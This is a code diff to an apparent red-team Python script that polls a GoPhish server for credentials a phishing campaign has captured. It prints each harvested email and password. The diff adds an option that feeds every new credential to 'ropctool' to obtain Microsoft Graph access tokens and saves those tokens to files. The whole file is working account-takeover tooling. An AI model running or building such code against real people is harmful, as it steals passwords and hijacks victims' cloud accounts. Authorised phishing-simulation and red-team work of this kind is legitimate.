@@ -2,15 +2,44 @@
 import argparse
 import json
 import os
+import ropctool
 import requests
 import urllib3
 
+from datetime import datetime
 from time import sleep
 from dotenv import load_dotenv
 from tabulate import tabulate
 
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 SEEN = set()
+
+def process_ropc_result(result, email, password):
+    if not result:
+        # empty dict -- this probably means creds failed
+        print("[!] No data returned from ropctool -- probably bad credentials.")
+        return -1
+    else:
+        # return codes --
+        # graph.windows.net but no graph.microsoft.com -- 1
+        # graph.microsoft.com but no graph.windows.net -- 2
+        # both -- 3
+        print("[+] Successful authentication with ropc! ")
+        for scope in result.keys():
+            print(f"[+] Scope: {scope}")
+            token_dict = result.get(scope)
+            for token_type in token_dict.keys():
+                token = token_dict.get(token_type)
+
+                # build file name to save token
+                username = email.split("@")[0]
+                file_name = f"{username}_{token_type}_{datetime.now().strftime('%Y%m%d-%H%M')}.txt"
+                with open(file_name, 'w') as outfile:
+                    outfile.write(token)
+                print(f"[+] Wrote {token_type} to {file_name}")
+
+    # TODO: figure out what to return for scopes
+    return 0
 
 def find_active_campaigns(session, api_url, search_term):
     resp = session.get(
@@ -19,7 +48,7 @@ def find_active_campaigns(session, api_url, search_term):
     resp.raise_for_status()
     return [c for c in resp.json().get("campaigns") if search_term.lower() in c["name"].lower() and c["status"] == "In progress"]
 
-def poll_campaign(session, api_url, campaign_id):
+def poll_campaign(session, api_url, campaign_id, do_ropc):
     resp = session.get(f"{api_url}/api/campaigns/{campaign_id}")
     resp.raise_for_status()
     campaign = resp.json()
@@ -45,14 +74,19 @@ def poll_campaign(session, api_url, campaign_id):
         entry = [email, password, timestamp]
         new_creds.append(entry)
 
-    # TODO: fire callback functions/actions when new creds come in.
-    # ideas: ropctool, roadrecon, findmeaccess, graphrunner, o365 login workflow? duo push?
+        # TODO: fire callback functions/actions when new creds come in.
+        # ideas: roadrecon, findmeaccess, graphrunner, o365 login workflow? duo push?
+        if do_ropc:
+            choice = input(f"[**] Run ropctool? {email} / {password}\t(y/N) ")
+            if "y" in choice.lower():
+                result = ropctool.run(email, password)
+                process_ropc_result(result, email, password)
 
     # not using tabulate here so that alignment stays consistent between different campaigns
     for email, password, timestamp in new_creds:
         print(f"{email:<40} {password:<30} {timestamp}")
 
-def main(campaign_name, dotenv_path):
+def main(campaign_name, dotenv_path, do_ropc):
     """
         poll gophish api for more creds related to a particular campaign
         - searches by campaign name to get campaign id(s)
@@ -84,13 +118,14 @@ def main(campaign_name, dotenv_path):
 
     while True:
         for campaign_id in campaign_ids:
-            poll_campaign(session, api_url, campaign_id)
+            poll_campaign(session, api_url, campaign_id, do_ropc)
         sleep(3)
 
 if __name__ == "__main__":
     parser = argparse.ArgumentParser(description="GoPhish tool")
     parser.add_argument("-c", "--campaign", required=True, help="Campaign name search term")
+    parser.add_argument("--ropc", action="store_true", help="Supply this flag to run ropctool when a new credential comes in")
     parser.add_argument("--dotenv-path", required=False, default="/root/bin/.env", help="Path to .env file")
     args = parser.parse_args()
     campaign_name = args.campaign.lower()
-    main(campaign_name, args.dotenv_path)
+    main(campaign_name, args.dotenv_path, args.ropc)
